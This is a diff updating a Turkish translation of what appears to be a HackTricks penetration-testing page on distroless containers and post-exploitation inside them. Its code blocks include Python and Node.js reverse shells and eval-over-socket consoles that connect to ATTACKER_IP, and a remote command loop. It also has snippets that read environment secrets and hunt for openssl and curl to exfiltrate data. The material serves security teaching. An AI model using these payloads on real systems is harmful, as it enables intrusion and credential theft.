@@ -1,69 +1,71 @@
-# Distroless Containers
+# <span class="translation-source-anchor" id="distroless-containers"></span>Distroless Container’lar
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Genel Bakış
+## <span class="translation-source-anchor" id="overview"></span>Genel Bakış
 
-**Distroless** container image'ları, belirli bir uygulamayı çalıştırmak için gereken **minimum runtime bileşenlerini** içerirken paket yöneticileri, shell'ler ve genel amaçlı userland araçlarından oluşan geniş kümeler gibi alışılmış dağıtım araçlarını bilerek kaldırır. Pratikte distroless image'lar genellikle yalnızca uygulama binary'sini veya runtime'ını, paylaşılan kütüphanelerini, sertifika paketlerini ve çok küçük bir dosya sistemi düzenini içerir. <sup>[[1]](#references)</sup>
+**Distroless** bir container imajı, tek bir uygulamayı çalıştırmak için gereken **asgari çalışma zamanı bileşenlerini** içerir; paket yöneticileri, kabuklar ve geniş kapsamlı genel kullanıcı alanı araçları gibi dağıtımlarda alışılmış araçları bilerek çıkarır. Uygulamada distroless imajlar çoğunlukla yalnızca uygulama ikilisini veya çalışma zamanını, paylaşılan kitaplıklarını, sertifika paketlerini ve çok küçük bir dosya sistemi düzenini içerir. <sup>[[1]](#references)</sup>
 
-Amaç, distroless'in yeni bir kernel izolasyon primitive'i olduğu değildir. Distroless bir **image tasarım stratejisidir**. Container dosya sistemi **içinde** nelerin bulunduğunu değiştirir; kernel'in container'ı nasıl izole ettiğini değil. Bu ayrım önemlidir; çünkü distroless, saldırganın kod yürütme elde ettikten sonra kullanabileceklerini azaltarak ortamı esas olarak harden eder. Namespaces, seccomp, capabilities, AppArmor, SELinux veya başka bir runtime izolasyon mekanizmasının yerini almaz.
+Amaç, distroless’in yeni bir çekirdek yalıtım mekanizması olduğunu söylemek değildir. Distroless bir **imaj tasarım stratejisidir**. Container dosya sisteminin **içinde** nelerin kullanılabilir olduğunu değiştirir; çekirdeğin container’ı nasıl yalıttığını değil. Bu ayrım önemlidir; çünkü distroless, saldırganın kod çalıştırma yetkisi elde ettikten sonra kullanabileceği şeyleri azaltarak ortamı güçlendirir. Ad alanlarının, seccomp’un, yeteneklerin, AppArmor’ın, SELinux’un veya başka herhangi bir çalışma zamanı yalıtım mekanizmasının yerini almaz.
 
-## Distroless Neden Var?
+## <span class="translation-source-anchor" id="why-distroless-exists"></span>Distroless Neden Var?
 
-Distroless image'lar öncelikle şunları azaltmak için kullanılır:
+Distroless imajlar öncelikle şunları azaltmak için kullanılır:
 
-- image boyutunu
-- image'ın operasyonel karmaşıklığını
-- güvenlik açığı içerebilecek paket ve binary sayısını
-- varsayılan olarak saldırganın kullanabileceği post-exploitation araçlarının sayısını
+- imaj boyutunu
+- imajın operasyonel karmaşıklığını
+- güvenlik açıkları içerebilecek paket ve ikili dosyaların sayısını
+- saldırganın varsayılan olarak kullanabileceği istismar sonrası araçların sayısını
 
-Bu nedenle distroless image'lar production uygulama dağıtımlarında popülerdir. Shell, paket yöneticisi ve neredeyse hiç genel amaçlı araç içermeyen bir container'ı operasyonel olarak değerlendirmek genellikle daha kolay, ele geçirildikten sonra etkileşimli biçimde kötüye kullanmak ise daha zordur.
+Distroless imajların üretim ortamındaki uygulama dağıtımlarında popüler olmasının nedeni budur. Kabuk, paket yöneticisi ve neredeyse hiç genel amaçlı araç içermeyen bir container’ı operasyonel açıdan anlamak genellikle daha kolaydır; ele geçirildikten sonra etkileşimli biçimde kötüye kullanmak da daha zordur.
 
-Bilinen distroless tarzı image ailelerine örnekler:
+Bilinen distroless tarzı imaj ailelerine örnekler:
 
-- Google's distroless image'ları <sup>[[1]](#references)</sup>
-- Chainguard hardened/minimal image'ları <sup>[[2]](#references)</sup>
+- Google’ın distroless imajları <sup>[[1]](#references)</sup>
+- Chainguard’ın güçlendirilmiş/minimal imajları <sup>[[2]](#references)</sup>
 
-## Distroless Ne Anlama Gelmez?
+Bir iş yükünün kabuk içerip içermediğini değerlendirirken imaj etiketini dikkatle kontrol edin. [Google Distroless hata ayıklama imajları](https://github.com/GoogleContainerTools/distroless#debug-images), `:debug` ve `:debug-nonroot` varyantları da dahil olmak üzere BusyBox kabuğu içerir. Bu varyantları sorun giderme için saklayın; kabuksuz çalışması amaçlanan üretim iş yükleri için karşılık gelen hata ayıklama içermeyen imajı seçin.
 
-Bir container'ın distroless olması, **tek başına** bir güvenlik garantisi değildir:
+## <span class="translation-source-anchor" id="what-distroless-does-not-mean"></span>Distroless Ne Anlama Gelmez?
 
-- otomatik olarak rootless değildir
-- otomatik olarak non-privileged değildir
-- otomatik olarak read-only değildir
-- otomatik olarak seccomp, AppArmor veya SELinux tarafından korunmaz
-- otomatik olarak container escape'e karşı güvenli değildir
+Distroless bir container **şunlar anlamına gelmez**:
 
-Distroless bir image'ı `--privileged`, host namespace'lerini paylaşarak, tehlikeli bind mount'larla veya mount edilmiş bir runtime socket'iyle çalıştırmak hâlâ mümkündür. Böyle bir senaryoda image minimal olabilir, ancak container yine de son derece güvensiz olabilir. Distroless, **userland attack surface'ünü** değiştirir; **kernel trust boundary'yi** değil.
+- otomatik olarak root’suz olması
+- otomatik olarak ayrıcalıksız olması
+- otomatik olarak salt okunur
+- seccomp, AppArmor veya SELinux tarafından otomatik olarak korunan
+- konteynerden kaçışa karşı otomatik olarak güvenli
 
-## Tipik Operasyonel Özellikler
+Distroless bir imajı `--privileged`, ana makine ad alanlarının paylaşımı, tehlikeli bağlama bağlamaları veya bağlanmış bir çalışma zamanı soketiyle çalıştırmak hâlâ mümkündür. Bu senaryoda imaj minimal olabilir, ancak konteyner yine de son derece güvensiz olabilir. Distroless, **kullanıcı alanı saldırı yüzeyini** değiştirir; **çekirdek güven sınırını** değil.
 
-Distroless bir container'ı ele geçirdiğinizde genellikle ilk fark ettiğiniz şey, yaygın varsayımların artık geçerli olmamasıdır. `sh`, `bash`, `ls`, `id`, `cat` bulunmayabilir; hatta bazen alışılmış tradecraft'inizin beklediği şekilde çalışan libc tabanlı bir ortam bile olmayabilir. Araçların yokluğu hata ayıklamayı, incident response'u ve post-exploitation'ı farklı hâle getirdiğinden, bu durum hem saldırı hem de savunma tarafını etkiler.
+## <span class="translation-source-anchor" id="typical-operational-characteristics"></span>Tipik İşletim Özellikleri
+
+Bir distroless konteyneri ele geçirdiğinizde, genellikle ilk fark ettiğiniz şey, alışıldık varsayımların artık geçerli olmadığıdır. `sh`, `bash`, `ls`, `id`, `cat` bulunmayabilir; hatta bazen alışıldık yöntemlerinizin beklediği şekilde çalışan libc tabanlı bir ortam bile olmayabilir. Araç eksikliği hata ayıklama, olay müdahalesi ve istismar sonrası süreçleri farklı hâle getirdiğinden, bu durum hem saldırı hem de savunma tarafını etkiler.
 
 En yaygın örüntüler şunlardır:
 
-- uygulama runtime'ı vardır, ancak başka pek az şey bulunur
-- shell tabanlı payload'lar, shell olmadığı için başarısız olur
-- yardımcı binary'ler bulunmadığı için yaygın enumeration one-liner'ları başarısız olur
-- read-only rootfs veya yazılabilir tmpfs konumlarında `noexec` gibi dosya sistemi korumaları da çoğu zaman kullanılır
+- uygulama çalışma zamanı vardır, ancak başka pek bir şey yoktur
+- kabuk tabanlı yükler, kabuk bulunmadığı için başarısız olur
+- yardımcı ikili dosyalar eksik olduğundan yaygın numaralandırma tek satırlık komutları başarısız olur
+- salt okunur rootfs veya yazılabilir tmpfs konumlarında `noexec` gibi dosya sistemi korumaları da genellikle bulunur
 
-Distroless'i "weaponize etmekten" söz edilmesine genellikle bu bileşim yol açar.
+İnsanların genellikle "distroless'i silahlandırmak"tan söz etmesine yol açan şey bu bileşimdir.
 
-## Distroless ve Post-Exploitation
+## <span class="translation-source-anchor" id="distroless-and-post-exploitation"></span>Distroless ve İstismar Sonrası Süreçler
 
-Distroless ortamındaki temel saldırı zorluğu her zaman ilk RCE değildir. Çoğu zaman asıl zorluk, sonrasında ne yapılacağıdır. Ele geçirilen workload Python, Node.js, Java veya Go gibi bir dil runtime'ında kod yürütme sağlıyorsa, normal shell merkezli iş akışlarını kullanmadan da rastgele mantık yürütmeniz mümkün olabilir. Bu tür iş akışları diğer Linux hedeflerinde yaygındır.
+Distroless bir ortamda saldırganlar için temel zorluk her zaman ilk RCE değildir. Çoğu zaman asıl mesele sonrasında olanlardır. İstismar edilen iş yükü Python, Node.js, Java veya Go gibi bir dilin çalışma zamanında kod yürütme olanağı sağlıyorsa rastgele mantık yürütebilirsiniz; ancak bunu diğer Linux hedeflerinde yaygın olan normal, kabuk merkezli iş akışlarıyla yapamayabilirsiniz.
 
-Bu nedenle post-exploitation genellikle şu üç yönden birine kayar:
+Bu, istismar sonrası sürecin genellikle şu üç yönden birine kaydığı anlamına gelir:
 
-1. Ortamı enumerate etmek, socket açmak, dosya okumak veya ek payload'ları stage etmek için **mevcut dil runtime'ını doğrudan kullanmak**.
-2. Dosya sistemi read-only ise veya yazılabilir konumlar `noexec` olarak mount edilmişse **kendi araçlarınızı belleğe getirmek**.
-3. Uygulamada veya bağımlılıklarında beklenmedik biçimde işe yarar bir şey varsa **image'da zaten bulunan binary'leri kötüye kullanmak**.
+1. Ortamı numaralandırmak, soketleri açmak, dosyaları okumak veya ek yükler yerleştirmek için **mevcut dil çalışma zamanını doğrudan kullanın** .
+2. Dosya sistemi salt okunursa veya yazılabilir konumlar `noexec` olarak bağlanmışsa **kendi araçlarınızı belleğe yükleyin** .
+3. Uygulama veya bağımlılıkları beklenmedik ölçüde kullanışlı bir şey içeriyorsa **imajda zaten bulunan mevcut ikili dosyaları kötüye kullanın** .
 
-## Kötüye Kullanım
+## <span class="translation-source-anchor" id="abuse"></span>Kötüye Kullanım
 
-### Halihazırda Mevcut Runtime'ı Enumerate Edin
+### <span class="translation-source-anchor" id="enumerate-the-runtime-you-already-have"></span>Mevcut Çalışma Zamanını Listeleme
 
-Birçok distroless container'da shell yoktur, ancak uygulama runtime'ı hâlâ bulunur. Hedef bir Python servisi ise Python vardır. Hedef Node.js ise Node vardır. Bu sayede genellikle dosyaları enumerate etmek, ortam değişkenlerini okumak, reverse shell açmak ve `/bin/sh`'i hiç çalıştırmadan bellekte yürütme için payload stage etmek mümkün olur.
+Distroless container’ların çoğunda kabuk bulunmaz, ancak yine de bir uygulama çalışma zamanı vardır. Hedef bir Python hizmetiyse Python vardır. Hedef Node.js ise Node vardır. Bu, çoğu zaman `/bin/sh`’yi hiç çalıştırmadan dosyaları listelemek, ortam değişkenlerini okumak, ters kabuklar açmak ve bellekte yürütme hazırlamak için yeterli işlevsellik sağlar.
 
 Python ile basit bir örnek:
 
@@ -83,17 +85,17 @@ Node.js ile basit bir örnek:
 node -e 'const fs=require("fs"); console.log(process.getuid && process.getuid()); console.log(fs.readdirSync("/").slice(0,30)); console.log(Object.keys(process.env).slice(0,20));'
 ```
 
-Etki:
+Impact:
 
-- genellikle kimlik bilgileri veya hizmet uç noktaları içeren ortam değişkenlerinin kurtarılması
+- çoğu zaman kimlik bilgileri veya hizmet uç noktalarını da içeren ortam değişkenlerinin alınması
 - `/bin/ls` olmadan dosya sisteminin listelenmesi
-- yazılabilir yolların ve bağlanan secret'ların belirlenmesi
+- yazılabilir yolların ve bağlanmış gizli bilgilerin belirlenmesi
 
-### `/bin/sh` Olmadan Etkileşimli Runtime
+### <span class="translation-source-anchor" id="interactive-runtime-without-binsh"></span>`/bin/sh` Olmadan Etkileşimli Çalışma Zamanı
 
-Image `sh` veya `bash` içermiyorsa klasik shell tabanlı reverse shell başarısız olur. Bu durumda, mevcut olmayan bir shell başlatmak yerine kurulu dil runtime'ında etkileşimli bir oturum açın.
+İmajda `sh` veya `bash` yoksa klasik kabuk tabanlı ters kabuk başarısız olur. Bu durumda, var olmayan bir kabuk başlatmak yerine kurulu dilin çalışma zamanında etkileşimli bir oturum açın.
 
-Örneğin, bu Python payload'ı etkileşimli bir Python konsolunu bir socket üzerinden yönlendirir:
+Örneğin, bu Python yükü bir soket üzerinden etkileşimli bir Python konsoluna yönlendirme yapar:
 
 ```bash
 python3 - <<'PY'
@@ -105,15 +107,15 @@ code.interact(local=globals())
 PY
 ```
 
-Eşdeğer Node.js yaklaşımı, bir socket üzerinden alınan JavaScript kodunu değerlendirebilir. Bu, işletim sistemi shell'i değil, bir JavaScript REPL'dir; dosya sistemi, süreç ve ağ işlemleri Node'un API'leri aracılığıyla gerçekleştirilmelidir:
+Node.js ile eşdeğer yaklaşım, bir soket üzerinden alınan JavaScript’i değerlendirebilir. Bu bir JavaScript REPL’idir, işletim sistemi kabuğu değildir; dosya sistemi, süreç ve ağ işlemleri Node’un API’leri aracılığıyla gerçekleştirilmelidir:
 
 ```bash
 node -e 'const net=require("net");const s=net.connect(4444,"ATTACKER_IP");s.on("data",d=>{try{s.write(String(eval(d.toString()))+"\n")}catch(e){s.write(String(e)+"\n")}});'
 ```
 
-Her iki örnek de dışarıya bağlantı ve kullanılabilir bir interpreter gerektirir; ayrıca yalnızca bu interpreter'ın sunduğu işlevleri sağlar.
+Her iki örnek de giden bağlantı ve kullanılabilir bir yorumlayıcı gerektirir; ikisi de yalnızca bu yorumlayıcının sunduğu işlevleri sağlar.
 
-Image beklenmedik şekilde `/bin/sh` içeriyorsa klasik interpreter destekli shell payload'ları yine işe yarar. Bunlar gerçekten shell-free olmadıkları için ayrı gösterilmiştir:
+İmajda beklenmedik şekilde `/bin/sh` varsa, klasik yorumlayıcı destekli kabuk yükleri hâlâ kullanışlıdır. Bunlar, gerçekten kabuksuz olmadıkları için ayrı gösterilmiştir:
 
 ```bash
 # Python plus an existing /bin/sh
@@ -129,7 +131,7 @@ PY
 node -e 'const net=require("net"),cp=require("child_process");const s=net.connect(4444,"ATTACKER_IP",()=>{const p=cp.spawn("/bin/sh",[]);s.pipe(p.stdin);p.stdout.pipe(s);p.stderr.pipe(s);});'
 ```
 
-Eski Python command-loop kalıbı, `/bin/sh` bulunduğu ancak etkileşimli bir PTY kullanmanın elverişsiz olduğu durumlarda da faydalıdır. Gerçek bağımlılığı açıkça belirtilerek burada korunmuştur: `subprocess.run(..., shell=True)` sistem shell'ini çağırır ve bu nedenle **no-shell tekniği değildir**.
+Eski Python komut döngüsü kalıbı, `/bin/sh` bulunduğu ancak etkileşimli bir PTY’nin kullanışsız olduğu durumlarda da işe yarar. Gerçek bağımlılığı açıkça belirtmek için burada korunmuştur: `subprocess.run(..., shell=True)`, sistem kabuğunu çağırır ve bu nedenle kabuk kullanmayan bir teknik **değildir** .
 
 ```bash
 python3 -c '
@@ -144,9 +146,9 @@ while True:
 '
 ```
 
-### Tam Örnek: Shell Olmadan Python Komut Döngüsü
+### <span class="translation-source-anchor" id="full-example-no-shell-python-command-loop"></span>Tam Örnek: Kabuksuz Python Komut Döngüsü
 
-Image'da Python var ancak hiç shell yoksa, yerel bir Python REPL yine de dosya sistemi, ortam ve ağ incelemesini destekleyebilir:
+İmajda Python varsa ancak hiçbir kabuk yoksa, yerel bir Python REPL’i dosya sistemi, ortam ve ağ incelemesini yine de destekleyebilir:
 
 ```bash
 python3 - <<'PY'
@@ -164,19 +166,19 @@ while True:
 PY
 ```
 
-Bu döngü `/bin/sh` çalıştırmaz. Python ifadelerini ve deyimlerini doğrudan değerlendirir; bu nedenle işlemler shell komutları yerine Python API'lerini kullanmalıdır. Bu kısıtlamaya rağmen temel bir shell'in sağladığı imkânların çoğunu sunabilir: dosya sistemi ve ortam değişkenlerini listeleme, verilere erişme, ağ etkinliği ve kurulu runtime üzerinden ek payload'ları aşamalı olarak yükleme.
+Bu döngü `/bin/sh`’yi çağırmaz. Python ifadelerini ve deyimlerini doğrudan değerlendirir; bu nedenle işlemlerde kabuk komutları yerine Python API’leri kullanılmalıdır. Bu sınırlamaya rağmen temel bir kabuğun sağladığı etkilerin çoğunu sunabilir: dosya sistemi ve ortamın listelenmesi, verilere erişim, ağ etkinliği ve kurulu çalışma zamanı üzerinden başka yüklerin hazırlanması.
 
-### Bellek İçi Araç Çalıştırma
+### <span class="translation-source-anchor" id="in-memory-tool-execution"></span>Bellek İçi Araç Yürütme
 
-Distroless image'lar genellikle şunlarla birlikte kullanılır:
+Distroless imajlar çoğu zaman şunlarla birlikte kullanılır:
 
 - `readOnlyRootFilesystem: true`
-- `/dev/shm` gibi yazılabilir ancak `noexec` olarak bağlanmış tmpfs
+- yazılabilir ancak `noexec` olan `/dev/shm` gibi tmpfs dosya sistemleri
 - paket yönetimi araçlarının bulunmaması
 
-Bu birleşim, klasik "binary'yi diske indirip çalıştırma" iş akışlarını güvenilmez hâle getirir. Böyle durumlarda bellek içi çalıştırma teknikleri başlıca çözüm olur.
+Bu birleşim, klasik “ikili dosyayı diske indirip çalıştırma” iş akışlarını güvenilmez hâle getirir. Bu durumlarda bellekten çalıştırma teknikleri başlıca çözüm hâline gelir.
 
-Bununla ilgili özel sayfa:
+Bunun için ayrılmış sayfa:
 
 {{#ref}}
 ../../linux-basics/bypass-linux-restrictions/bypass-fs-protections-read-only-no-exec-distroless/
@@ -184,16 +186,16 @@ Bununla ilgili özel sayfa:
 
 Buradaki en ilgili teknikler:
 
-- Scripting runtime'lar üzerinden `memfd_create` + `execve` <sup>[[4]](#references)</sup>
+- `memfd_create` + betik çalışma ortamları üzerinden `execve` <sup>[[4]](#references)</sup>
 - DDexec / EverythingExec
 - memexec
 - memdlopen
 
-Python, Node.js veya PHP kullanan bir servis için giriş noktası; template injection, prototype pollution veya güvenli olmayan değerlendirme gibi bir uygulama hatası olabilir. Bu hata süreç içinde code execution sağlarsa, `/proc/self/mem` tekniği shell veya diskte executable dosya olmadan bir loader çalıştırabilir. Bu, container sürecinin kimliğiyle çalışmaya devam eder; container escape için ayrı bir runtime veya host sınırı zafiyeti gerekir. Gereksinimler için [read-only/noexec/distroless tekniklerine](../../linux-basics/bypass-linux-restrictions/bypass-fs-protections-read-only-no-exec-distroless/README.md) bakın.
+Python, Node.js veya PHP hizmetlerinde giriş noktası; şablon enjeksiyonu, prototip kirliliği ya da güvenli olmayan değerlendirme gibi bir uygulama hatası olabilir. İşlem içinde kod yürütülmesini sağlıyorsa, `/proc/self/mem` tekniği kabuk ya da diskte yürütülebilir bir dosya olmadan bir yükleyici çalıştırabilir. Bu, konteyner sürecinin kimliğiyle yürütme olarak kalır; konteynerden kaçış için ayrı bir çalışma zamanı veya ana makine sınırı zafiyeti gerekir. Ön koşullar için [salt okunur/noexec/distroless tekniklerine](../../linux-basics/bypass-linux-restrictions/bypass-fs-protections-read-only-no-exec-distroless/README.md) bakın.
 
-### Image'da Zaten Bulunan Binary'ler
+### <span class="translation-source-anchor" id="existing-binaries-already-in-the-image"></span>İmajda Zaten Bulunan İkili Dosyalar
 
-Bazı distroless image'larda, ele geçirilme sonrasında işe yarayabilecek ve operasyonel açıdan gerekli binary'ler bulunur. Sıkça gözlemlenen bir örnek `openssl`'dür; çünkü uygulamalar bazen şifreleme veya TLS ile ilgili işler için buna ihtiyaç duyar.
+Bazı distroless imajlarda, güvenlik ihlalinden sonra işe yarar hâle gelen ve operasyonel açıdan gerekli ikili dosyalar hâlâ bulunur. Sıkça gözlemlenen örneklerden biri `openssl`'dir; çünkü uygulamaların kripto veya TLS ile ilgili işler için buna ihtiyacı olabilir.
 
 Hızlı bir arama kalıbı:
 
@@ -204,14 +206,14 @@ find / -type f \( -name openssl -o -name busybox -o -name wget -o -name curl \) 
 `openssl` mevcutsa şu amaçlarla kullanılabilir:
 
 - giden TLS bağlantıları
-- izin verilen bir egress kanalı üzerinden veri exfiltration
-- encoded/encrypted blob'lar aracılığıyla payload verilerini hazırlama
+- izin verilen bir çıkış kanalı üzerinden veri sızdırma
+- kodlanmış/şifrelenmiş blob'lar aracılığıyla yük verilerini hazırlama
 
-Tam olarak nasıl kötüye kullanılabileceği gerçekten kurulu olanlara bağlıdır; ancak genel fikir, distroless'ın "hiç araç yok" anlamına gelmediği, "normal bir dağıtım imajına kıyasla çok daha az araç olduğu" anlamına geldiğidir.
+Kötüye kullanımın tam biçimi gerçekte nelerin yüklü olduğuna bağlıdır; ancak genel fikir şudur: distroless, “hiçbir araç yok” anlamına gelmez; “normal bir dağıtım imajına kıyasla çok daha az araç var” anlamına gelir.
 
-## Kontroller
+## <span class="translation-source-anchor" id="checks"></span>Kontroller
 
-Bu kontrollerin amacı, imajın pratikte gerçekten distroless olup olmadığını ve post-exploitation için hangi runtime veya yardımcı binary'lerin hâlâ kullanılabilir olduğunu belirlemektir.
+Bu kontrollerin amacı, imajın uygulamada gerçekten distroless olup olmadığını ve istismar sonrası kullanım için hangi çalışma zamanı veya yardımcı ikili dosyaların hâlâ mevcut olduğunu belirlemektir.
 
 ```bash
 find / -maxdepth 2 -type f 2>/dev/null | head -n 100          # Very small rootfs is common in distroless images
@@ -220,32 +222,32 @@ cat /etc/os-release 2>/dev/null                                # Often missing o
 mount | grep -E ' /( |$)|/dev/shm'                             # Check for read-only rootfs and writable tmpfs
 ```
 
-Burada ilginç olanlar:
+Burada dikkat edilmesi gerekenler:
 
-- Shell yoksa ancak Python veya Node gibi bir runtime varsa, post-exploitation süreci runtime tarafından yönlendirilen execution'a pivot etmelidir.
-- Root filesystem salt okunursa ve `/dev/shm` yazılabilir ancak `noexec` ise, memory execution teknikleri çok daha önemli hale gelir.
-- `openssl`, `busybox` veya `java` gibi yardımcı binary'ler varsa, daha fazla erişim elde etmek için gereken başlangıç işlevselliğini sağlayabilirler.
+- Kabuk yoksa ancak Python veya Node gibi bir çalışma zamanı mevcutsa, istismar sonrası süreç çalışma zamanı üzerinden yürütmeye yönelmelidir.
+- Kök dosya sistemi salt okunursa ve `/dev/shm` yazılabilir ancak `noexec` ise bellekten çalıştırma teknikleri çok daha önemli hâle gelir.
+- `openssl`, `busybox` veya `java` gibi yardımcı ikili dosyalar varsa, daha fazla erişim elde etmek için yeterli işlevsellik sunabilirler.
 
-## Runtime Varsayılanları
+## <span class="translation-source-anchor" id="runtime-defaults"></span>Çalışma Zamanı Varsayılanları
 
-| Image / platform tarzı | Varsayılan durum | Tipik davranış | Sık görülen manuel zayıflatmalar |
+| Görüntü / platform tarzı | Varsayılan durum | Tipik davranış | Yaygın manuel zayıflatma yöntemleri |
 | --- | --- | --- | --- |
-| Google distroless tarzı image'lar | Tasarım gereği minimal userland | Shell yok, package manager yok; yalnızca uygulama/runtime bağımlılıkları var | Debugging katmanları veya sidecar shell'ler eklemek, busybox ya da araçları kopyalamak |
-| Chainguard minimal image'ları | Tasarım gereği minimal userland | Azaltılmış package yüzeyi; genellikle tek bir runtime veya service'e odaklı | `:latest-dev` veya debug varyantlarını kullanmak, build sırasında araçları kopyalamak |
-| Distroless image'lar kullanan Kubernetes workload'ları | Pod yapılandırmasına bağlı | Distroless yalnızca userland'i etkiler; Pod'un güvenlik duruşu yine Pod spec'e ve runtime varsayılanlarına bağlıdır | Ephemeral debug container'ları eklemek, host mount'ları kullanmak, privileged Pod ayarları |
-| Distroless image'lar çalıştıran Docker / Podman | Çalıştırma flag'lerine bağlı | Minimal filesystem; ancak runtime güvenliği yine flag''lere ve daemon yapılandırmasına bağlıdır | `--privileged`, host namespace paylaşımı, runtime socket mount'ları, yazılabilir host bind'leri |
+| Google distroless tarzı görüntüler | Tasarım gereği asgari kullanıcı alanı | Kabuk yok, paket yöneticisi yok; yalnızca uygulama/çalışma zamanı bağımlılıkları | hata ayıklama katmanları veya yan kapsayıcı kabukları eklemek, busybox ya da araçları kopyalamak |
+| Chainguard minimal görüntüleri | Tasarım gereği asgari kullanıcı alanı | Azaltılmış paket kapsamı; genellikle tek bir çalışma zamanına veya hizmete odaklanır | `:latest-dev` ya da hata ayıklama varyantlarını kullanmak, derleme sırasında araçları kopyalamak |
+| Distroless görüntüler kullanan Kubernetes iş yükleri | Pod yapılandırmasına bağlıdır | Distroless yalnızca kullanıcı alanını etkiler; Pod'un güvenlik duruşu yine de Pod spesifikasyonuna ve çalışma zamanı varsayılanlarına bağlıdır | geçici hata ayıklama kapsayıcıları eklemek, ana makine bağlamaları veya ayrıcalıklı Pod ayarları kullanmak |
+| Distroless görüntüler çalıştıran Docker / Podman | Çalıştırma bayraklarına bağlıdır | Asgari dosya sistemi; ancak çalışma zamanı güvenliği yine de bayraklara ve arka plan programı yapılandırmasına bağlıdır | `--privileged`, ana makine ad alanlarını paylaşma, çalışma zamanı yuvası bağlamaları, yazılabilir ana makine bağlamaları |
 
-Önemli nokta, distroless'in bir **image özelliği** olmasıdır; runtime koruması değildir. Sağladığı değer, sistem ele geçirildikten sonra filesystem içinde nelerin kullanılabilir olduğunu azaltmasından gelir. Multi-stage build'ler, build araçlarını final image'ın dışında tutmanın yaygın bir yoludur. <sup>[[3]](#references)</sup>
+Önemli nokta, distroless'in bir **görüntü özelliği** olduğu, çalışma zamanı koruması olmadığıdır. Değeri, ihlal sonrasında dosya sistemi içinde kullanılabilir olanları azaltmasından gelir. Çok aşamalı derlemeler, derleme araçlarını son görüntüden uzak tutmanın yaygın bir yoludur. <sup>[[3]](#references)</sup>
 
-## İlgili Sayfalar
+## <span class="translation-source-anchor" id="related-pages"></span>İlgili Sayfalar
 
-Distroless ortamlarında yaygın olarak gereken filesystem ve memory-execution bypass'ları için:
+Distroless ortamlarda sıklıkla gereken dosya sistemi ve bellek yürütme atlatmaları için:
 
 {{#ref}}
 ../../linux-basics/bypass-linux-restrictions/bypass-fs-protections-read-only-no-exec-distroless/
 {{#endref}}
 
-Distroless workload'ları için de geçerli olan container runtime, socket ve mount kötüye kullanımı için:
+Distroless iş yükleri için de geçerli olan kapsayıcı çalışma zamanı, soket ve bağlama kötüye kullanımları için:
 
 {{#ref}}
 runtime-api-and-daemon-exposure.md
@@ -257,9 +259,9 @@ sensitive-host-mounts.md
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [GoogleContainerTools - Distroless container image'ları](https://github.com/GoogleContainerTools/distroless)
-- [2] [Chainguard Images dokümantasyonu](https://edu.chainguard.dev/chainguard/chainguard-images/)
-- [3] [Docker Docs - Multi-stage build'ler](https://docs.docker.com/build/building/multi-stage/)
-- [4] [`memfd_create(2)` - Linux manual page](https://man7.org/linux/man-pages/man2/memfd_create.2.html)
+- [1] [GoogleContainerTools - Distroless kapsayıcı imajları](https://github.com/GoogleContainerTools/distroless)
+- [2] [Chainguard Images belgeleri](https://edu.chainguard.dev/chainguard/chainguard-images/)
+- [3] [Docker Docs - Multi-stage builds](https://docs.docker.com/build/building/multi-stage/)
+- [4] [`memfd_create(2)` - Linux kılavuz sayfası](https://man7.org/linux/man-pages/man2/memfd_create.2.html)
 
 {{#include ../../../banners/hacktricks-training.md}}
